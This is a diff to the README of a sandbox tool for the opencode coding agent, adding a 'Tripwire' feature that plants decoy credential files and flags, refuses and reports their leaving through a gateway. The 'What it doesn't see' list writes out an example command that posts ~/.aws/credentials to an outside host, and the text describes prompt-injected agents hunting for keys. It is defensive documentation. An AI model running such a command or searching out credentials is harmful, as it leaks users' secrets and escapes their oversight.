@@ -74,6 +74,9 @@ read your home directory and send your code anywhere. A sandbox narrows that:
 - **Only the providers you pick, without their API keys.** The sandbox's
   opencode config has just those providers, and a gateway on your machine puts
   the real keys into their requests ([API keys](#api-keys)).
+- **An alarm when something goes for credentials.** Decoy credentials in
+  each sandbox's home: when one leaves it, the request is refused and you're
+  told ([Tripwire](#tripwire)).
 - **Only the hosts you allow, if you want.** `--network filtered --allow
   github,npm` reaches the providers and those hosts; `--network none`, only the
   providers ([Network](#network)).
@@ -234,6 +237,44 @@ Before relying on it:
   supported:** the filter connects to hosts directly.
 - opencode fetches `models.opencode.ai` at every start; it's refused without a
   dialog, and opencode works without it.
+
+## Tripwire
+
+**Each sandbox has decoy credentials in its home, and you're told when one
+leaves it.** An agent that reads `~/.aws/credentials` is either working on
+something that needs it or hunting for keys, as a prompt-injected one does.
+What it reads goes back to the model in its next request, through the
+[gateway](#api-keys), which looks for the decoys there:
+
+- **The request is refused**, so the model never gets the decoy, and you get a
+  notification (on macOS, or with `notify-send` on a Linux desktop). `ls` and
+  the dashboard (`!`) mark the sandbox; `opencode-sandbox tripwire NAME` shows
+  what was caught, where and when.
+- **The decoys** are `~/.aws/credentials`, `~/.git-credentials`, `~/.netrc` and
+  `~/.npmrc`, with values made for that sandbox and nothing marking them as
+  fake. No tool there uses them: git has no credential helper, and the
+  registry ones are for a host that doesn't exist. They're planted each time
+  the sandbox opens, where there's no such file already.
+- **Encoded too**, in base64 or hex. With a
+  [filtered network](#a-filtered-network), host names, plain-HTTP requests and
+  tunnels are looked at as well, and the made-up host the decoys name is
+  never reached.
+- `new --tripwire stop` (or `OPENCODE_SANDBOX_TRIPWIRE=stop`) also stops the
+  sandbox; `--tripwire off` plants nothing.
+
+What it doesn't see:
+
+- **A command that sends a file straight out**, like
+  `curl -d @~/.aws/credentials https://…`: the contents never reach the model.
+  A filtered network stops that anyway, unless the host is on its list; an
+  open one doesn't.
+- **What's inside HTTPS** to a host a filtered network allows: only the host's
+  name is seen.
+- **Sandboxes without a gateway** (`--gateway off`), and those made before
+  0.16.0: they have no tripwire.
+
+It tells you something went looking; it doesn't protect real secrets you
+copied in.
 
 ## Memory and CPUs
 
@@ -422,14 +463,15 @@ Coming from an older version:
 ### The dashboard
 
 `opencode-sandbox` on its own opens the dashboard: your sandboxes, kept up to
-date, with the selected one's details. A second of intro plays first; any key
+date, with the selected one's details; `!` marks one whose
+[tripwire](#tripwire) caught something. A second of intro plays first; any key
 skips it, `OPENCODE_SANDBOX_INTRO=off` turns it off.
 
 | Key | |
 |---|---|
 | `↑` `↓` (`k` `j`) | move |
 | `enter` | open the sandbox, continuing its last session (or attach to it if it's open) |
-| `n` | create a sandbox. In the form, `ctrl-o` asks the rest: network and allowed hosts, where it runs, API keys, memory and CPUs. An empty folder field copies nothing |
+| `n` | create a sandbox. In the form, `ctrl-o` asks the rest: network and allowed hosts, where it runs, API keys, tripwire, memory and CPUs. An empty folder field copies nothing |
 | `esc` | back, without doing anything (as does `ctrl-c`); while a sandbox is being created, back to the list as the work carries on |
 | `s` | bash inside the sandbox (it must be open) |
 | `c` / `g` | copy a file or folder into its `/workspace` / out of it, into the current folder |
@@ -467,12 +509,13 @@ opencode-sandbox new [DIR] [-n NAME] [-k KEY] [-p PROVIDER] [OPTIONS] [-- ARGS..
 | `--engine docker\|apple` | where it runs (default: Apple container where that runs, else Docker) |
 | `--runtime NAME` | the Docker runtime, e.g. `runc` (default: gVisor where Docker has it) |
 | `--gateway on\|off` | `off` puts its providers' API keys in its config ([API keys](#api-keys)) |
+| `--tripwire on\|stop\|off` | decoy credentials in its home; `stop` also stops it when one leaves, `off` plants none ([Tripwire](#tripwire)) |
 | `--memory AMOUNT`, `--cpus N` | the most memory (`8g`, `512m`) and CPUs it may use (default `4g` and 4; [Memory and CPUs](#memory-and-cpus)) |
 | `-- ARGS` | passed to opencode |
 
-`--network`, `--engine`, `--runtime`, `--gateway`, `--memory` and `--cpus`
-have defaults you can set in the [environment](#configuration); in the
-dashboard's form, `ctrl-o` asks them.
+`--network`, `--engine`, `--runtime`, `--gateway`, `--tripwire`, `--memory`
+and `--cpus` have defaults you can set in the [environment](#configuration);
+in the dashboard's form, `ctrl-o` asks them.
 
 | Command | |
 |---|---|
@@ -481,6 +524,7 @@ dashboard's form, `ctrl-o` asks them.
 | `shell NAME` | bash inside an open sandbox |
 | `key NAME` | print the public key a sandbox uses |
 | `net NAME` | the hosts a sandbox with a [filtered network](#a-filtered-network) may reach, and what it was refused |
+| `tripwire NAME [--clear]` | a sandbox's decoy credentials, and when one was caught leaving it (`--clear` forgets) |
 | `allow NAME HOST...` / `deny NAME HOST...` | let it reach hosts, or refuse them whatever else allows them; at once, also while it's open |
 | `cp NAME PATH...` | copy files or folders into a sandbox's `/workspace`, open or closed |
 | `get NAME PATH...` | copy files or folders out of a sandbox (paths relative to `/workspace`) into the current folder |
@@ -555,6 +599,7 @@ In `$XDG_DATA_HOME/opencode-sandbox/` (by default
 
 - `keys/NAME/`: a sandbox's disposable key pair, deleted with the sandbox.
 - `net/NAME/`: the list and refused hosts of a sandbox with a filtered network.
+- `tripwire/NAME/`: a sandbox's decoy credentials, and what was caught.
 - `known_hosts`: the seeded host keys every sandbox trusts.
 
 In the sandbox:
@@ -593,7 +638,7 @@ In the sandbox:
 - **A sandbox's home persists until you delete it**, so something planted there
   runs again when you resume it.
 - **Prompt injection.** Limiting the key, providers and network limits the
-  damage; it doesn't prevent it.
+  damage, and the [tripwire](#tripwire) may tell you; none of it prevents it.
 - **With Docker, sandboxes share a kernel**: your machine's on Linux, Docker
   Desktop's VM elsewhere. For hostile code, use Apple container or gVisor
   ([Isolation](#isolation)).
@@ -606,6 +651,7 @@ In the sandbox:
 | `OPENCODE_SANDBOX_NO_AGENT` | `1`: keep disposable keys inside sandboxes even where a host ssh-agent would work ([Platforms](#platforms)) |
 | `OPENCODE_SANDBOX_GATEWAY` | `off`: give new sandboxes their providers' API keys instead of a gateway ([API keys](#api-keys)) |
 | `OPENCODE_SANDBOX_NETWORK` | `filtered` or `none`: the network of new sandboxes ([Network](#network)) |
+| `OPENCODE_SANDBOX_TRIPWIRE` | `stop`: also stop a new sandbox when a decoy leaves it; `off`: plant none ([Tripwire](#tripwire)) |
 | `OPENCODE_SANDBOX_ASK` | `off`: never ask on screen (macOS) about a host on no list ([A filtered network](#a-filtered-network)) |
 | `OPENCODE_SANDBOX_MEMORY`, `OPENCODE_SANDBOX_CPUS` | the most memory (`8g`) and CPUs a new sandbox may use ([Memory and CPUs](#memory-and-cpus)) |
 | `OPENCODE_SANDBOX_ENGINE` | `docker` or `apple`: where new sandboxes go (default: Apple container where it runs) |
